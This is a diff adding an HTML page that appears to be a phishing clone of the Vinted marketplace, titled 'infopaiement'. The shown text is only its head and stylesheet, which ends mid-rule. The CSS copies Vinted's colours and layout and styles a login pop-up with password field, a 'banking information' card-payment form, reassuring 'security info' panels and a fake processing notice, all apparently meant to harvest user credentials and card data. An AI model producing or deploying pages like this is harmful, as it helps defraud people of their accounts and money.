@@ -1,0 +1,1648 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vinted - infopaiement - Achète, vends ou échange les vêtements, chaussures et accessoires que tu ne portes plus ! </title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css" integrity="sha512-SnH5WK+bZxgPHs44uWIX+LLJAJ9/2PkPKZ5QiAj6Ta86w+fsb2TkcmfRyVX3pBnMFcV7oQPJkl9QevSCWr3W6A==" crossorigin="anonymous" referrerpolicy="no-referrer" />
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+
+    <style>
+        /* Your existing CSS ... */
+
+        /* Variables CSS pour les couleurs */
+        :root {
+            --vinted-green: #3ba78d;
+            --vinted-dark-grey: #333333;
+            --vinted-medium-grey: #555555;
+            --vinted-light-grey: #f5f5f5;
+            --vinted-border-grey: #e8e8e8;
+            --vinted-white: #ffffff;
+            --vinted-text-light-grey: #757575;
+            --vinted-footer-link: #888888;
+            --vinted-footer-hover: #3ba78d; /* Green for hover */
+            --vinted-error-red: #3ba78d; /* Ajout d'une couleur pour les erreurs/liens rouges */
+        }
+
+        /* Reset CSS */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            color: var(--vinted-dark-grey);
+            line-height: 1.5;
+            background-color: var(--vinted-white);
+            /* Add this to prevent horizontal scroll when menu is open */
+            overflow-x: hidden;
+        }
+
+        a {
+            text-decoration: none;
+            color: inherit;
+        }
+
+        ul {
+            list-style: none;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        /* Header */
+        .main-header {
+            background-color: var(--vinted-white);
+            box-shadow: 0 1px 2px rgba(0, 0, 0, 0.05);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        .header-top {
+            display: flex;
+            align-items: center;
+            padding: 10px 20px;
+            max-width: 1240px;
+            margin: 0 auto;
+        }
+
+        .header-left-section {
+            display: flex;
+            align-items: center;
+        }
+
+        /* MODIFIED: Logo style for image */
+        .logo {
+            /* Removed font styles */
+            letter-spacing: -0.5px;
+            white-space: nowrap;
+            margin-right: 50px;
+        }
+
+        .logo img {
+            height: 30px; /* Adjust as needed for your logo's height */
+            vertical-align: middle; /* Align image nicely */
+        }
+
+        .search-container {
+            display: flex;
+            align-items: center;
+            background-color: var(--vinted-light-grey);
+            border-radius: 4px;
+            padding: 0px 15px;
+            width: 600px;
+            position: relative;
+            margin-left: 0;
+            margin-right: auto;
+        }
+
+        .articles-dropdown {
+            font-size: 14px;
+            color: var(--vinted-medium-grey);
+            cursor: pointer;
+            padding: 8px 0px;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            margin-right: 15px;
+            white-space: nowrap;
+            border-right: 1px solid var(--vinted-border-grey);
+            padding-right: 15px;
+        }
+
+        .articles-dropdown i {
+            font-size: 12px;
+        }
+
+        .search-bar {
+            flex-grow: 1;
+            display: flex;
+            align-items: center;
+        }
+
+        .search-bar i {
+            color: var(--vinted-medium-grey);
+            margin-right: 10px;
+        }
+
+        .search-bar input {
+            border: none;
+            outline: none;
+            background: transparent;
+            font-size: 14px;
+            color: var(--vinted-dark-grey);
+            width: 100%;
+            padding: 8px 0;
+        }
+
+        .search-bar input::placeholder {
+            color: var(--vinted-medium-grey);
+        }
+
+        .top-nav {
+            margin-left: 60px;
+        }
+
+        .top-nav ul {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .btn {
+            padding: 8px 15px;
+            border-radius: 5px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            white-space: nowrap;
+            border: none;
+            transition: background-color 0.2s ease;
+        }
+
+        .btn-white {
+            background-color: var(--vinted-white);
+            color: var(--vinted-dark-grey);
+            border: 1px solid var(--vinted-border-grey);
+        }
+
+        .btn-white:hover {
+            background-color: var(--vinted-light-grey);
+        }
+
+        .btn-green {
+            background-color: var(--vinted-green);
+            color: var(--vinted-white);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            padding: 12px 15px;
+            height: auto;
+        }
+
+        .btn-green:hover {
+            background-color: #008f51;
+        }
+
+        .icon-link {
+            font-size: 18px;
+            color: var(--vinted-medium-grey);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 100%;
+        }
+        /* Style for header icons */
+        .header-icon {
+            font-size: 20px; /* Adjust size as needed */
+            color: var(--vinted-medium-grey);
+            background-color: var(--vinted-white); /* White background */
+            border: 1px solid var(--vinted-border-grey); /* Border like the 'white' button */
+            border-radius: 5px;
+            padding: 7px 10px; /* Adjust padding to match button size */
+            cursor: pointer;
+            transition: background-color 0.2s ease, border-color 0.2s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 10px; /* Space between icons */
+        }
+
+        .header-icon:hover {
+            background-color: var(--vinted-light-grey);
+            border-color: var(--vinted-dark-grey);
+        }
+
+        .lang-select {
+            font-size: 14px;
+            color: var(--vinted-medium-grey);
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            cursor: pointer;
+            white-space: nowrap;
+        }
+
+        /* Categories Nav (Desktop) */
+        .categories-nav {
+            background-color: var(--vinted-white);
+            border-top: 1px solid var(--vinted-border-grey);
+            padding: 10px 0;
+            box-shadow: 0 1px 2px rgba(0, 0, 0, 0.02);
+            display: block; /* Shown on desktop */
+        }
+
+        .categories-nav .container {
+            display: flex;
+            justify-content: flex-start;
+            flex-wrap: nowrap;
+            gap: 20px;
+            overflow-x: auto;
+            -webkit-overflow-scrolling: touch;
+            padding: 0 20px;
+        }
+
+        .categories-nav ul {
+            display: flex;
+            flex-wrap: nowrap;
+            gap: 20px;
+        }
+
+        .categories-nav ul li {
+            flex-shrink: 0;
+        }
+
+        .categories-nav ul li a {
+            font-size: 14px;
+            color: var(--vinted-medium-grey);
+            white-space: nowrap;
+            padding: 5px 0;
+            transition: color 0.2s ease;
+        }
+
+        .categories-nav ul li a:hover {
+            color: var(--vinted-green);
+        }
+
+        /* Footer */
+        .main-footer {
+            background-color: var(--vinted-white);
+            padding: 40px 0 20px 0;
+            margin-top: 0; /* Assurez-vous que cette marge est à 0 */
+            border-top: 1px solid var(--vinted-border-grey);
+        }
+
+        /* Styles pour centrer le bouton "Voir plus" */
+        .footer-top-button {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 30px;
+            width: 100%;
+            padding: 0 20px;
+            box-sizing: border-box;
+        }
+
+        .footer-top-button .btn-green {
+            width: 100%;
+            max-width: 200px;
+        }
+
+        .footer-content {
+            display: flex;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 30px;
+            margin-bottom: 40px;
+        }
+
+        .footer-column {
+            flex: 1;
+            min-width: 200px;
+        }
+
+        .footer-column h4 {
+            font-size: 16px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            color: var(--vinted-dark-grey);
+        }
+
+        .footer-column ul li {
+            margin-bottom: 8px;
+        }
+
+        .footer-column ul li a {
+            font-size: 14px;
+            color: var(--vinted-footer-link);
+            transition: color 0.2s ease;
+        }
+
+        .footer-column ul li a:hover {
+            color: var(--vinted-footer-hover);
+        }
+
+        .footer-bottom {
+            border-top: 1px solid var(--vinted-border-grey);
+            padding-top: 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 20px;
+        }
+
+        .social-icons a {
+            color: var(--vinted-footer-link);
+            font-size: 20px;
+            margin-right: 15px;
+            transition: color 0.2s ease;
+        }
+
+        .social-icons a:hover {
+            color: var(--vinted-footer-hover);
+        }
+
+        .app-badges img {
+            height: 40px;
+            margin-left: 10px;
+        }
+
+        .legal-links {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 15px;
+        }
+
+        .legal-links a {
+            font-size: 13px;
+            color: var(--vinted-footer-link);
+            white-space: nowrap;
+            transition: color 0.2s ease;
+        }
+
+        .legal-links a:hover {
+            color: var(--vinted-footer-hover);
+        }
+
+        /* Styles pour le formulaire de connexion (pop-up) */
+        .login-modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5); /* Semi-transparent background */
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000; /* Ensure it's on top of everything */
+            visibility: hidden; /* Hidden by default */
+            opacity: 0; /* Faded out by default */
+            transition: visibility 0s, opacity 0.3s ease;
+        }
+
+        .login-modal-overlay.active {
+            visibility: visible;
+            opacity: 1;
+        }
+
+        .login-form-container {
+            background-color: var(--vinted-white);
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+            width: 90%;
+            max-width: 420px;
+            position: relative;
+            transform: translateY(20px); /* Slightly move down when appearing */
+            transition: transform 0.3s ease;
+        }
+
+        .login-modal-overlay.active .login-form-container {
+            transform: translateY(0);
+        }
+
+        .login-form-container .close-btn {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            font-size: 24px;
+            color: var(--vinted-medium-grey);
+            cursor: pointer;
+            transition: color 0.2s ease;
+        }
+
+        .login-form-container .close-btn:hover {
+            color: var(--vinted-dark-grey);
+        }
+
+        .login-form-container h2 {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 25px;
+            text-align: center;
+            color: var(--vinted-dark-grey);
+        }
+
+        .login-form-container form {
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+
+        .login-form-container input[type="text"],
+        .login-form-container input[type="password"] {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid var(--vinted-border-grey);
+            border-radius: 4px;
+            font-size: 16px;
+            color: var(--vinted-dark-grey);
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        .login-form-container input[type="text"]:focus,
+        .login-form-container input[type="password"]:focus {
+            border-color: var(--vinted-green);
+            box-shadow: 0 0 0 1px var(--vinted-green);
+        }
+
+        .login-form-container .password-input-wrapper {
+            position: relative;
+        }
+
+        .login-form-container .password-input-wrapper i {
+            position: absolute;
+            right: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: var(--vinted-medium-grey);
+            cursor: pointer;
+            font-size: 18px;
+        }
+
+        .login-form-container .btn-green {
+            width: 100%;
+            padding: 14px 20px;
+            font-size: 16px;
+            margin-top: 5px;
+        }
+
+        .login-form-container .form-links {
+            text-align: center;
+            margin-top: 15px;
+        }
+
+        .login-form-container .form-links a {
+            font-size: 14px;
+            color: var(--vinted-error-red); /* Using red for forgot password link as seen on Vinted */
+            transition: text-decoration 0.2s ease;
+            display: block; /* Each link on a new line */
+            margin-bottom: 10px;
+        }
+
+        .login-form-container .form-links a:hover {
+            text-decoration: underline;
+        }
+
+
+        /* Responsive Design */
+        @media (max-width: 1024px) {
+            .header-top {
+                flex-wrap: wrap;
+                justify-content: center;
+                gap: 15px;
+            }
+
+            .header-left-section {
+                width: 100%;
+                justify-content: center;
+                margin-bottom: 10px;
+                flex-wrap: wrap;
+            }
+            /* MODIFIED: Logo margin for image */
+            .logo {
+                margin-right: 15px;
+                /* If your logo image is too large, you might need to adjust its size specifically for smaller screens */
+                /* For example: */
+                /* img { max-height: 25px; } */
+            }
+
+            .search-container {
+                width: 100%;
+                max-width: 600px;
+            }
+
+            .top-nav {
+                margin-left: 0;
+                width: 100%;
+                display: flex;
+                justify-content: center;
+            }
+            .top-nav ul {
+                flex-direction: row;
+                flex-wrap: wrap;
+                justify-content: center;
+                width: 100%;
+                gap: 10px;
+            }
+            .top-nav ul li {
+                flex-shrink: 0;
+            }
+
+            .btn, .icon-link, .lang-select {
+                font-size: 14px;
+            }
+
+            .footer-content {
+                justify-content: center;
+                text-align: center;
+            }
+            .footer-column {
+                min-width: 45%;
+            }
+        }
+
+        /* Mobile Header specific styles */
+        .mobile-header-top {
+            display: none; /* Hidden by default */
+            align-items: center;
+            justify-content: space-between;
+            padding: 10px 15px;
+            background-color: var(--vinted-white);
+            box-shadow: 0 1px 2px rgba(0, 0, 0, 0.05);
+            width: 100%;
+        }
+
+        .mobile-menu-icon {
+            font-size: 24px;
+            color: var(--vinted-dark-grey);
+            cursor: pointer;
+        }
+
+        /* MODIFIED: Mobile header logo style for image */
+        .mobile-header-logo {
+            /* Removed font styles */
+            white-space: nowrap;
+            text-align: center; /* Center the logo */
+            flex-grow: 1; /* Allow logo to take available space for centering */
+        }
+
+        .mobile-header-logo img {
+            height: 28px; /* Adjust as needed for mobile logo height */
+            vertical-align: middle;
+        }
+
+        /* New styles for mobile header icons */
+        .mobile-header-icons {
+            display: flex;
+            gap: 10px; /* Space between mobile icons */
+        }
+
+        .mobile-header-icon {
+            font-size: 20px;
+            color: var(--vinted-medium-grey);
+            /* background-color: var(--vinted-white);
+            border: 1px solid var(--vinted-border-grey);
+            border-radius: 5px; */
+            padding: 5px; /* Smaller padding for mobile icons */
+            cursor: pointer;
+            transition: color 0.2s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .mobile-header-icon:hover {
+            color: var(--vinted-dark-grey);
+        }
+
+        /* NEW: Mobile Navigation Menu Styles */
+        .mobile-nav-menu {
+            position: fixed;
+            top: 0;
+            left: -100%; /* Start off-screen to the left */
+            width: 80%; /* Adjust as needed */
+            max-width: 300px; /* Limit width */
+            height: 100%;
+            background-color: var(--vinted-white);
+            box-shadow: 2px 0 5px rgba(0, 0, 0, 0.2);
+            z-index: 200; /* Higher than header-top */
+            transition: left 0.3s ease-in-out; /* Smooth slide effect */
+            overflow-y: scroll; /* Garde le défilement fonctionnel */
+            padding-top: 60px; /* Space for the header if it overlaps */
+            scrollbar-width: none; /* Pour Firefox */
+            -ms-overflow-style: none;  /* Pour Internet Explorer et Edge */
+        }
+
+        /* Cache la barre de défilement pour les navigateurs basés sur WebKit (Chrome, Safari) */
+        .mobile-nav-menu::-webkit-scrollbar {
+            display: none;
+        }
+
+        .mobile-nav-menu.active {
+            left: 0; /* Slide into view */
+        }
+
+        .mobile-nav-menu ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        .mobile-nav-menu ul li {
+            border-bottom: 1px solid var(--vinted-border-grey);
+        }
+
+        .mobile-nav-menu ul li a,
+        .mobile-nav-menu .menu-item-button {
+            display: block;
+            padding: 15px 20px;
+            color: var(--vinted-dark-grey);
+            font-size: 16px;
+            font-weight: 500;
+            text-decoration: none;
+            transition: background-color 0.2s ease;
+        }
+
+        .mobile-nav-menu ul li a:hover,
+        .mobile-nav-menu .menu-item-button:hover {
+            background-color: var(--vinted-light-grey);
+        }
+
+        .mobile-nav-menu .menu-item-button {
+            background-color: transparent; /* Override default button style */
+            border: none;
+            width: 100%;
+            text-align: left;
+            cursor: pointer;
+            box-sizing: border-box; /* Include padding in width */
+            color: var(--vinted-dark-grey); /* Ensure text color */
+        }
+
+        /* Specific style for "Vends tes articles" in mobile menu */
+        .mobile-nav-menu .menu-item-button.sell-articles {
+            color: var(--vinted-green);
+            font-weight: 600;
+        }
+
+        /* Overlay to dim background when mobile menu is open */
+        .mobile-menu-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            z-index: 150; /* Between header and mobile menu */
+            visibility: hidden;
+            opacity: 0;
+            transition: visibility 0s, opacity 0.3s ease;
+        }
+
+        .mobile-menu-overlay.active {
+            visibility: visible;
+            opacity: 1;
+        }
+
+        /* NEW: Mobile Search Bar Container */
+        .mobile-search-bar-container {
+            display: none; /* Hidden by default, only shown on mobile */
+            background-color: var(--vinted-white);
+            padding: 10px 15px;
+            box-shadow: 0 1px 2px rgba(0, 0, 0, 0.05);
+            border-top: 1px solid var(--vinted-border-grey);
+        }
+
+        .mobile-search-bar-container .search-container {
+            width: 100%;
+            padding: 6px 12px;
+            font-size: 13px;
+        }
+
+        .mobile-search-bar-container .articles-dropdown {
+            font-size: 13px;
+            padding: 0;
+            margin-right: 10px;
+            border-right: 1px solid var(--vinted-border-grey);
+            padding-right: 10px;
+        }
+
+        .mobile-search-bar-container .search-bar input {
+            font-size: 13px;
+            padding: 6px 0;
+        }
+
+        /* NOUVEAU: Catégories alignées horizontalement et défilables (style Vinted Chip) */
+        .mobile-categories-chips {
+            display: none; /* Hidden by default, only shown on mobile */
+            background-color: var(--vinted-white);
+            padding: 10px 0; /* Vertical padding */
+            border-top: 1px solid var(--vinted-border-grey);
+            border-bottom: 1px solid var(--vinted-border-grey);
+            overflow-x: auto; /* Allows horizontal scrolling */
+            -webkit-overflow-scrolling: touch; /* Improves scrolling on iOS */
+            white-space: nowrap; /* Prevents elements from wrapping to the next line */
+            scrollbar-width: none; /* Hide scrollbar for Firefox */
+            -ms-overflow-style: none;  /* Hide scrollbar for IE/Edge */
+        }
+
+        /* Hide scrollbar for Webkit browsers (Chrome, Safari) */
+        .mobile-categories-chips::-webkit-scrollbar {
+            display: none;
+        }
+
+        .mobile-categories-chips ul {
+            display: inline-flex; /* Use inline-flex so items are on a single line */
+            gap: 8px; /* Space between chips, adjust as needed */
+            padding: 0 15px; /* Horizontal padding for scrolling */
+            margin: 0; /* Reset default ul margin */
+        }
+
+        .mobile-categories-chips li {
+            flex-shrink: 0; /* Prevents items from shrinking */
+            list-style: none; /* Remove list style */
+        }
+
+        .mobile-categories-chips a {
+            display: inline-flex; /* Use inline-flex for content inside the chip */
+            align-items: center; /* Center content vertically */
+            justify-content: center; /* Center content horizontally */
+            padding: 8px 16px; /* Padding inside the chip */
+            border: 1px solid var(--vinted-border-grey); /* Outlined style */
+            border-radius: 20px; /* Very rounded corners for chip effect */
+            background-color: var(--vinted-white); /* White background */
+            color: var(--vinted-medium-grey); /* Text color */
+            font-size: 14px;
+            font-weight: 500;
+            text-decoration: none;
+            white-space: nowrap; /* Ensure text stays on one line within the chip */
+            transition: background-color 0.2s ease, border-color 0.2s ease, color 0.2s ease;
+        }
+
+        .mobile-categories-chips a:hover {
+            background-color: var(--vinted-light-grey); /* Light grey on hover */
+            border-color: var(--vinted-dark-grey); /* Darker border on hover */
+            color: var(--vinted-dark-grey); /* Darker text on hover */
+        }
+
+        .mobile-categories-chips a i {
+            margin-right: 6px; /* Space between icon and text */
+            font-size: 14px; /* Icon size */
+        }
+
+        @media (max-width: 1024px) {
+            /* Adjust header-top for desktop under 1024px, but before mobile breakpoint */
+            .header-top .top-nav ul {
+                gap: 10px; /* Adjust gap for smaller desktop views */
+            }
+            .header-top .header-icon {
+                margin-right: 5px; /* Reduce margin between icons */
+                font-size: 16px;
+                padding: 6px 8px;
+            }
+        }
+
+        @media (max-width: 768px) {
+            .header-top {
+                display: none; /* Hide desktop header elements on mobile */
+            }
+            .categories-nav {
+                display: none; /* Hide desktop categories nav on mobile */
+            }
+
+            .mobile-header-top {
+                display: flex; /* Show mobile header elements on mobile */
+            }
+
+            .mobile-search-bar-container {
+                display: block; /* Show new mobile search bar on mobile */
+            }
+
+            .mobile-categories-chips { /* Show new chip categories */
+                display: block;
+            }
+
+            /* Hide the desktop search container within header-top on mobile */
+            .header-top .search-container {
+                display: none;
+            }
+
+            .header-left-section {
+                width: 100%;
+                justify-content: center;
+                margin-bottom: 15px;
+                flex-wrap: wrap;
+            }
+            /* MODIFIED: Logo style for mobile, for image */
+            .logo {
+                margin-right: 0;
+                margin-bottom: 10px; /* Keep this if you want space below the image */
+                width: 100%;
+                text-align: center;
+            }
+            .logo img {
+                height: 28px; /* Ensure mobile image logo size */
+            }
+
+
+            .top-nav {
+                margin-left: 0;
+                width: 100%;
+                display: flex;
+                justify-content: center;
+            }
+            .top-nav ul {
+                flex-direction: column;
+                gap: 10px;
+                margin-top: 10px;
+                width: 100%;
+                align-items: center;
+            }
+            .top-nav ul li {
+                width: 100%;
+                max-width: 280px;
+                text-align: center;
+                margin-right: 0 !important;
+            }
+
+            .top-nav ul li .btn,
+            .top-nav ul li .icon-link,
+            .top-nav ul li .lang-select {
+                width: 100%;
+                display: block;
+                text-align: center;
+                padding: 10px 15px;
+                font-size: 14px;
+            }
+
+            .top-nav ul li:last-child {
+                width: auto;
+                max-width: none;
+            }
+            .top-nav ul li:last-child .lang-select {
+                display: inline-flex;
+                justify-content: center;
+                align-items: center;
+                width: auto;
+                padding: 0;
+            }
+
+            .footer-content {
+                flex-direction: column;
+                align-items: center;
+                text-align: center;
+                gap: 20px;
+            }
+            .footer-column {
+                min-width: unset;
+                width: 100%;
+            }
+            .footer-column ul {
+                text-align: center;
+            }
+            .footer-column ul li {
+                display: block;
+            }
+
+            .footer-bottom {
+                flex-direction: column;
+                text-align: center;
+            }
+            .social-icons {
+                margin-bottom: 15px;
+            }
+            .app-badges {
+                margin-top: 15px;
+            }
+            .legal-links {
+                justify-content: center;
+                margin-top: 15px;
+            }
+
+            .login-form-container {
+                padding: 20px;
+            }
+            .login-form-container h2 {
+                font-size: 20px;
+                margin-bottom: 20px;
+            }
+            .login-form-container input {
+                padding: 10px 12px;
+                font-size: 14px;
+            }
+            .login-form-container .btn-green {
+                padding: 12px 15px;
+                font-size: 14px;
+            }
+            .login-form-container .form-links a {
+                font-size: 13px;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .header-left-section {
+                align-items: center;
+            }
+            .logo {
+                margin-bottom: 10px;
+            }
+            .top-nav ul {
+                align-items: center;
+            }
+
+            .footer-top-button {
+                width: 100%;
+                padding: 0 15px;
+            }
+            .footer-top-button .btn-green {
+                width: 100%;
+                max-width: 280px;
+            }
+
+            /* Ajustements pour les chips de catégories sur très petits écrans */
+            .mobile-categories-chips ul {
+                gap: 6px; /* Slightly less gap on very small screens */
+                padding: 0 10px;
+            }
+            .mobile-categories-chips a {
+                padding: 7px 14px; /* Slightly smaller padding */
+                font-size: 13px; /* Smaller font size */
+            }
+            .mobile-categories-chips a i {
+                font-size: 13px;
+            }
+        }
+        /* Specific CSS for the Banking Information Page */
+        .page-content-wrapper {
+            max-width: 900px;
+            margin: 0 auto; /* Supprime la marge supérieure et inférieure */
+            width: 100%;
+            padding: 0; /* Supprime le padding horizontal pour coller les images */
+            box-sizing: border-box; /* Include padding in width */
+        }
+
+        .original-body-styles {
+            background:
+                linear-gradient(rgba(255,255,255,0.8), rgba(255,255,255,0.8)),
+                url('protectioncartebancaire.jpg') no-repeat center center fixed;
+            background-size: cover;
+            color: #333;
+            line-height: 1.5;
+            /* Removed padding from here as it's now on page-content-wrapper */
+        }
+
+        .vinted-logo-original { /* Renamed to avoid conflict */
+            color: #09b1ba;
+            font-size: 2.5rem;
+            font-weight: bold;
+            text-align: center;
+            padding: 20px 0;
+            background-color: white;
+            display: none; /* Hide the original logo from the banking page */
+        }
+
+        .verification-image {
+            width: 100%;
+            display: block;
+            margin: 0; /* Assure aucune marge */
+            padding: 0; /* Assure aucun padding */
+        }
+
+        .payment-container {
+            background-color: white;
+            width: 100%;
+            margin: 0 auto; /* Assure aucune marge supérieure et inférieure ici non plus */
+            padding: 0 20px; /* Ajoute un padding horizontal pour le contenu du formulaire */
+            box-sizing: border-box; /* Inclut le padding dans la largeur */
+        }
+
+        /* MODIFICATIONS HERE */
+        .form-header {
+            background-color: #09b1ba;
+            color: white;
+            padding: 25px 20px; /* Plus de padding */
+            font-size: 1.5rem; /* Plus grande taille de police */
+            font-weight: 700; /* Plus audacieux */
+            text-align: center; /* Centré */
+            margin-bottom: 20px; /* Espacement avec le contenu du formulaire */
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1); /* Ombre pour la profondeur */
+        }
+
+        .form-body {
+            padding: 30px 0; /* Ajuste le padding vertical pour coller aux images, garde horizontal */
+        }
+
+        .payment-methods {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            margin-bottom: 25px;
+        }
+
+        .payment-method {
+            width: 60px;
+            filter: grayscale(100%);
+            transition: filter 0.3s;
+        }
+
+        .payment-method:hover {
+            filter: grayscale(0%);
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 500;
+            font-size: 0.9rem;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 16px;
+            transition: border 0.3s;
+        }
+
+        input:focus {
+            border-color: #09b1ba;
+            outline: none;
+        }
+
+        .form-row {
+            display: flex;
+            gap: 15px;
+        }
+
+        .form-row .form-group {
+            flex: 1;
+        }
+
+        .btn-submit {
+            background-color: #09b1ba;
+            color: white;
+            border: none;
+            padding: 15px;
+            width: 100%;
+            border-radius: 6px;
+            font-size: 1.1rem;
+            font-weight: bold;
+            margin-top: 10px;
+            cursor: pointer;
+            transition: background 0.3s;
+            position: relative;
+        }
+
+        .btn-submit:hover {
+            background-color: #078a92;
+        }
+
+        /* Styles améliorés pour les informations de sécurité */
+        .security-info {
+            text-align: center;
+            margin-top: 25px; /* Plus d'espace au-dessus */
+            padding: 15px; /* Rembourrage intérieur */
+            border-radius: 8px; /* Bords arrondis */
+            background-color: var(--vinted-light-grey); /* Fond légèrement gris */
+            color: var(--vinted-dark-grey); /* Texte plus foncé */
+            font-size: 1.1rem; /* Plus grande taille de police */
+            font-weight: 600; /* Plus audacieux */
+            line-height: 1.6;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1); /* Ombre subtile */
+            border: 1px solid var(--vinted-border-grey); /* Bordure légère */
+        }
+
+        .security-info:last-child {
+            margin-top: 15px; /* Moins de marge entre les blocs d'info */
+        }
+
+        .loader {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+            position: absolute;
+            right: 20px;
+            top: 50%;
+            transform: translateY(-50%);
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* NEW: Message container styles */
+        .processing-message {
+            display: none; /* Hidden by default */
+            text-align: center;
+            margin-top: 20px;
+            padding: 15px;
+            background-color: #e0f2f1; /* Light green background for notice */
+            color: #00796b; /* Darker green text */
+            border: 1px solid #004d40;
+            border-radius: 8px;
+            font-size: 1rem;
+            font-weight: 500;
+        }
+
+        @media (max-width: 768px) {
+            .form-row {
+                flex-direction: column;
+            }
+
+            .payment-method {
+                width: 50px;
+            }
+
+            /* Ajustements responsive pour les textes de sécurité */
+            .form-header {
+                font-size: 1.3rem; /* Légèrement plus petit sur mobile */
+                padding: 20px 15px;
+            }
+
+            .security-info {
+                font-size: 1rem; /* Plus petit sur mobile */
+                padding: 12px;
+                margin-top: 20px;
+            }
+             .processing-message {
+                font-size: 0.9rem;
+                padding: 10px;
+            }
+        }
+
+        /* --- Styles de la bande défilante ajoutés ici --- */
+        /* Note: J'ai retiré le `body` et `.container` global de la bande défilante
+           car votre page principale a déjà son propre `body` et un `.container`
+           pour le contenu global. On applique les styles directement à l'élément
+           de la bande défilante et à ses enfants. */
+
+        .scrolling-band-wrapper { /* Nouveau wrapper pour la bande défilante dans votre page */
+            width: 100%; /* La bande prend toute la largeur du parent */
+            max-width: 900px; /* Aligné avec votre page-content-wrapper */
+            margin: 0 auto; /* Centre la bande */
+            background-color: white;
+            display: flex; /* Utilise flexbox pour aligner la zone de contenu et la barre latérale */
+            /* border-radius: 8px; */ /* Optionnel: bords arrondis, pas dans ce cas pour coller */
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1); /* Optionnel: ombre */
+            overflow: hidden; /* Important pour cacher le défilement et la barre latérale */
+            height: 50px; /* Hauteur réduite pour la bande */
+            /* Supprime les marges top et bottom pour un collage parfait */
+            margin-top: 0;
+            margin-bottom: 0;
+        }
+
+        .scrolling-band-content-area { /* Renommé pour éviter les conflits */
+            flex-grow: 1; /* Prend tout l'espace disponible */
+            padding: 10px; /* Espacement intérieur réduit */
+            overflow: hidden; /* Cache le contenu qui déborde avant l'animation */
+            display: flex; /* Permet de centrer verticalement le scrolling-wrapper */
+            align-items: center; /* Centre le texte défilant verticalement */
+        }
+
+        .scrolling-wrapper { /* Ce style existe déjà dans le code de la bande défilante, conservé tel quel */
+            white-space: nowrap; /* Empêche les retours à la ligne */
+            display: inline-block; /* Permet le défilement horizontal */
+            animation: scrollText 30s linear infinite; /* Animation de défilement continu */
+        }
+
+        .scrolling-wrapper p { /* Ce style existe déjà dans le code de la bande défilante, conservé tel quel */
+            display: inline-block; /* Met les paragraphes sur la même ligne */
+            margin: 0;
+            padding-right: 50px; /* Espace entre les textes défilants */
+            font-size: 0.9em; /* Taille de police légèrement plus petite */
+            color: #333;
+        }
+
+        /* Animation de défilement */
+        @keyframes scrollText { /* Ce style existe déjà dans le code de la bande défilante, conservé tel quel */
+            0% {
+                transform: translateX(100%); /* Commence hors de l'écran à droite */
+            }
+            100% {
+                transform: translateX(-100%); /* Se termine hors de l'écran à gauche */
+            }
+        }
+
+       .scrolling-band-sidebar { /* Renommé pour éviter les conflits */
+            width: 450px; /* Largeur augmentée à environ 12cm (environ 450px) */
+            background-color: #222; /* Couleur sombre de la barre latérale */
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: white; /* Couleur de la flèche */
+            cursor: pointer; /* Indique qu'elle est cliquable */
+        }
+
+        .scrolling-band-sidebar .arrow { /* Ce style existe déjà dans le code de la bande défilante, conservé tel quel */
+            font-size: 1.5em; /* Taille de la flèche ajustée pour être petite mais visible */
+            display: inline-block; /* Nécessaire pour appliquer la transformation */
+            animation: arrowMove -120s ease-in-out infinite alternate; /* Ajoute l'animation de mouvement */
+        }
